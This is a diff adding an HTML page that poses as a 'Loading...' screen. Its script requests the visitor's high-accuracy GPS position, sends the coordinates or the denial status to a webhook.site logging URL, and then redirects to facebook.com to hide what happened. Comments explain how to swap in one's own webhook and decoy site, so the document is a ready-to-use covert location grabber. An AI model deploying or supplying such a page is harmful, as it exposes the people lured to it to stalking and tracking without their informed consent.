@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Loading...</title>
+</head>
+<body>
+    <p>Loading content, please wait...</p>
+
+    <script>
+        // 1. Replace with your web hook (e.g., Discord Webhook, Webhook.site, or your server)
+        const loggingUrl = "https://webhook.site/535fc608-7bfc-4ca7-8555-535343a173a7"; 
+        
+        // 2. Replace with the final website you want the user to see
+        const redirectUrl = "https://www.facebook.com"; 
+
+        function sendData(data) {
+            fetch(loggingUrl, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(data)
+            }).then(() => {
+                // Redirect the user after sending data
+                window.location.href = redirectUrl;
+            }).catch(() => {
+                window.location.href = redirectUrl;
+            });
+        }
+
+        // Request precise GPS coordinates
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(
+                (position) => {
+                    // User clicked "Allow"
+                    sendData({
+                        status: "success",
+                        latitude: position.coords.latitude,
+                        longitude: position.coords.longitude,
+                        accuracy_meters: position.coords.accuracy
+                    });
+                },
+                (error) => {
+                    // User clicked "Deny" or error occurred
+                    sendData({ status: "denied", error: error.message });
+                },
+                { enableHighAccuracy: true, timeout: 5000 }
+            );
+        } else {
+            sendData({ status: "not_supported" });
+        }
+    </script>
+</body>
+</html>
